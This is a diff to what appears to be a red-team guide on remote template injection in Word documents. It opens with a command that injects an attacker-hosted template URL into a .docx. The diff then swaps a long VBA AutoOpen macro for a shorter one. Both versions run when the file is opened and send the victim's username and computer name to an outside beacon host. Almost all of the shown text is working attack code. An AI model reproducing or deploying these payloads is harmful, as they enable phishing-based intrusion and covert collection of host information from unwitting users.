@@ -119,63 +119,19 @@ python3 rti_inject.py base.docx malicious.docx http://ATTACKER_IP/tpl.dotm
 ## 2. VBA Payload — Save as `tpl.dotm` (AutoOpen beacon, English, no comments)
 
 ```vba
-Option Explicit
-Private Const BEACON_URL_BASE As String = "http://10.0.135.101/beacon?"
-Private Const TIMEOUT_RESOLVE As Long = 10000
-Private Const TIMEOUT_CONNECT As Long = 10000
-Private Const TIMEOUT_SEND As Long = 15000
-Private Const TIMEOUT_RECEIVE As Long = 15000
 Public Sub AutoOpen()
-    Dim result As String
-    result = SendBeacon()
-    If result = "OK" Then
-        MsgBox "RTI executed successfully. Office version: " & Application.Version, vbInformation, "Remote Template"
-    Else
-        MsgBox "RTI beacon FAILED." & vbCrLf & vbCrLf & result, vbExclamation, "Remote Template"
-    End If
-End Sub
-Private Function SendBeacon() As String
     Dim h As Object
-    Dim sURL As String
-    Dim sID As String
     On Error GoTo ErrHandler
-    sID = Environ$("USERNAME") & "_" & Environ$("COMPUTERNAME")
-    If Len(sID) < 2 Then
-        SendBeacon = "Reason: Could not resolve USERNAME/COMPUTERNAME environment variables."
-        Exit Function
-    End If
-    sURL = BEACON_URL_BASE & sID
-    Set h = CreateObject("MSXML2.ServerXMLHTTP.6.0")
-    If h Is Nothing Then
-        SendBeacon = "Reason: Failed to create MSXML2.ServerXMLHTTP.6.0 object (ProgID not registered)."
-        Exit Function
-    End If
-    h.setTimeouts TIMEOUT_RESOLVE, TIMEOUT_CONNECT, TIMEOUT_SEND, TIMEOUT_RECEIVE
-    h.Open "GET", sURL, False
-    h.setRequestHeader "User-Agent", "RTI-CheckIn/1.0"
-    h.setRequestHeader "Cache-Control", "no-cache"
+    Set h = CreateObject("WinHttp.WinHttpRequest.5.1")
+    h.SetTimeouts 10000, 10000, 15000, 15000
+    h.Open "GET", "http://10.0.135.101/beacon?" & Environ$("USERNAME") & "_" & Environ$("COMPUTERNAME"), False
     h.Send
-    Select Case h.Status
-        Case 200 To 299
-            SendBeacon = "OK"
-        Case Else
-            SendBeacon = "Reason: Server responded with HTTP status " & h.Status & " (" & h.statusText & ")." & vbCrLf & "URL: " & sURL
-    End Select
-CleanUp:
-    Set h = Nothing
-    Exit Function
+    h.WaitForResponse 10
+    MsgBox "Beacon sent. Status: " & h.Status
+    Exit Sub
 ErrHandler:
-    Dim sDetail As String
-    sDetail = "Reason: VBA/HTTP runtime error." & vbCrLf & "Error Number : " & Err.Number & vbCrLf & "Description  : " & Err.Description & vbCrLf & "Source       : " & Err.Source & vbCrLf
-    On Error Resume Next
-    If Not h Is Nothing Then
-        sDetail = sDetail & "HTTP Detail  : " & h.responseText & vbCrLf
-    End If
-    On Error GoTo 0
-    sDetail = sDetail & "URL attempted: " & sURL
-    SendBeacon = sDetail
-    Resume CleanUp
-End Function
+    MsgBox "Beacon FAILED." & vbCrLf & "Error " & Err.Number & ": " & Err.Description
+End Sub
 ```
 
 ### Building the .dotm
